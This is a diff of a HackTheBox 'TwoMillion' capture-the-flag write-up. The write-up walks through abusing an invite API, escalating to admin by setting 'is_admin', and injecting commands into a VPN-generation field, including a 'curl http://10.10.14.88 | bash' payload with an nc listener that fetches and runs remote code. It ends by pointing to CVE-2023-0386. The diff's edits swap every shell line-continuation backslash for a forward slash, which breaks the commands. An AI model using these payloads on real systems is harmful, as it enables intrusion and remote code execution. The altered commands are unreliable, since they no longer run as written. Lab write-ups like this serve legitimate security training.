@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   TwoMillion HackTheBox Easy Linux machine writeup covering abusing the API to
   generate a valid invite code, abusing the API to elevate our privilege to
@@ -77,8 +77,8 @@ nmap -sCV -p22,80 2million.htb-oN targeted
 #### Resource discovery with Gobuster
 
 ```bash
-gobuster dir -u http://2million.htb/ \
--w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt \
+gobuster dir -u http://2million.htb/ /
+-w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt /
 -t 100 -r --exclude-length 1674
 ```
 
@@ -98,8 +98,8 @@ This JavaScript file is heavily obfuscated using the classic `eval(function(p,a,
 #### Appel initial :
 
 ```bash
-curl -X POST \
-     -H "Content-Type: application/json" \
+curl -X POST /
+     -H "Content-Type: application/json" /
      http://2million.htb/api/v1/invite/how/to/generate
 ```
 
@@ -118,8 +118,8 @@ In order to generate the invite code, make a POST request to /api/v1/invite/gene
 #### Request:
 
 ```bash
-curl -X POST \
-     -H "Content-Type: application/json" \
+curl -X POST /
+     -H "Content-Type: application/json" /
      http://amillion.htb/api/v1/invite/generate
 ```
 
@@ -156,9 +156,9 @@ By visiting `/api`, we can observe the available routes.
 #### Attempting to generate VPN config (initial failure)
 
 ```bash
-curl -v -X POST \
-     -H "Content-Type: application/json" \
-     --cookie "session=vk54bhldiqdlml8prnse47fkv3" \
+curl -v -X POST /
+     -H "Content-Type: application/json" /
+     --cookie "session=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/vpn/generate
 ```
 
@@ -173,42 +173,42 @@ Answer: Not allowed.
 We test changing user settings with the route:
 
 ```bash
-curl -X PUT \
-     -H "Content-Type: application/json" \
-     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" \
+curl -X PUT /
+     -H "Content-Type: application/json" /
+     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/settings/update
 ```
 
 > {"status":"danger","message":"Missing parameter: email"}
 
 ```bash
-curl -X PUT \
-     -H "Content-Type: application/json" \
-     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" \
+curl -X PUT /
+     -H "Content-Type: application/json" /
+     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/settings/update -d '{"email": "jordan@jordan.com"}'
 ```
 
-> {"status":"danger","message":"Missing parameter: is\_admin"}
+> {"status":"danger","message":"Missing parameter: is/_admin"}
 
 ```bash
-curl -X PUT \
-     -H "Content-Type: application/json" \
-     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" \
+curl -X PUT /
+     -H "Content-Type: application/json" /
+     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/settings/update -d '{"email": "jordan@jordan.com", "is_admin": 1}'
 ```
 
 > Answer:
 >
-> {"id":15,"username":"Jordan","is\_admin":1}
+> {"id":15,"username":"Jordan","is/_admin":1}
 
 <figure><img src="../../../.gitbook/assets/image (460).png" alt=""><figcaption></figcaption></figure>
 
 #### Checking our admin status
 
 ```bash
-curl -s -X GET \
-     -H "Content-Type: application/json" \
-     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" \
+curl -s -X GET /
+     -H "Content-Type: application/json" /
+     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/auth | jq
 {
   "message": true
@@ -220,9 +220,9 @@ curl -s -X GET \
 ### RCE via Command Injection
 
 ```bash
-curl -s -X POST \
-     -H "Content-Type: application/json" \
-     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" \
+curl -s -X POST /
+     -H "Content-Type: application/json" /
+     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/vpn/generate -d '{"username": "jordan@jordan.com"}'
 ```
 
@@ -231,9 +231,9 @@ curl -s -X POST \
 Attempt to inject command into field `username`:
 
 ```bash
-curl -s -X POST \
-     -H "Content-Type: application/json" \
-     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" \
+curl -s -X POST /
+     -H "Content-Type: application/json" /
+     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/vpn/generate -d '{"username": "jordan;id #"}'
 ```
 
@@ -257,9 +257,9 @@ nc -nvlp 443
 3. **Sending the order**
 
 ```bash
-curl -s -X POST \
-     -H "Content-Type: application/json" \
-     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" \
+curl -s -X POST /
+     -H "Content-Type: application/json" /
+     -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/vpn/generate -d '{"username": "jordan;curl http://10.10.14.88 | bash"}'    
 ```
 
@@ -307,7 +307,7 @@ When connecting, a message informs us of the presence of a **new email**. By rea
 
 <figure><img src="../../../.gitbook/assets/image (471).png" alt=""><figcaption></figcaption></figure>
 
-This message puts us on the trail of a **known vulnerability in OverlayFS**:\
+This message puts us on the trail of a **known vulnerability in OverlayFS**:/
 **CVE-2023-0386** – a local privilege escalation vulnerability in the Linux kernel.
 
 ## Exploitation de CVE-2023-0386 – OverlayFS Privilege Escalation
